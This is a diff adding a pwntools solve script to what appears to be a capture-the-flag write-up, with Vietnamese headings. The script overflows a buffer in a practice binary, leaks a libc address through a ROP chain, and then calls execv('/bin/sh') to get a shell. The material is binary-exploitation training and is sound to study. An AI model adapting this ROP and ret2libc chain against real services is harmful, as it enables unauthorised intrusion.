@@ -693,3 +693,66 @@ p.sendlineafter(b'lua chon> ', b'1')
 p.sendlineafter(b'Ten khach hang> ', payload)
 p.sendlineafter(b'lua chon> ', b'5')
 ```
+
+# Script solve của em
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("./chall_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-linux-x86-64.so.2",checksec=False)
+
+context.binary = exe
+
+
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+            b*0x0000000000401273
+            c
+            ''')
+else:
+    p = remote("addr", 1337)
+ret = 0x40101a
+mov_rax_rbp = 0x0000000000401180
+got_puts = 0x404fc0
+mov_rsi_rax = 0x4012dd
+customer_name = 0x405060
+### CUSTOMER NAME = GOT
+p.sendlineafter(b'lua chon> ',b'1')
+p.sendlineafter(b'Ten khach hang> ',p64(got_puts))
+
+### LEAK LIBC
+p.sendlineafter(b'lua chon> ',b'3')
+payload = b'A'*0x40
+payload += p64(customer_name)
+payload += p64(mov_rax_rbp)
+payload += p64(ret)
+payload += p64(mov_rsi_rax)
+p.sendafter(b'Ghi chu don hang> ', payload)
+
+p.recvuntil(b'Da dat hang. Cam on quy khach.\n')
+libc_leak = u64(p.recvn(6) + b'\0\0')
+log.info("LIBC LEAK: " + hex(libc_leak))
+libc.address = libc_leak - 0x87cc0
+
+### RET TO SHELL
+pop_rdi = 0x000000000010f84b + libc.address
+pop_rsi = 0x0000000000110b3d + libc.address
+
+
+payload = b'A'*8        #byte rac    
+payload += p64(pop_rdi) + p64(next(libc.search(b'/bin/sh\0')))      #rip
+payload += p64(pop_rsi) + p64(0)     
+payload += p64(libc.sym['execv'])                   
+p.sendlineafter(b'lua chon> ', b'1')
+p.sendlineafter(b'Ten khach hang> ', payload)
+p.sendlineafter(b'lua chon> ', b'5')
+
+p.interactive()
+
+```
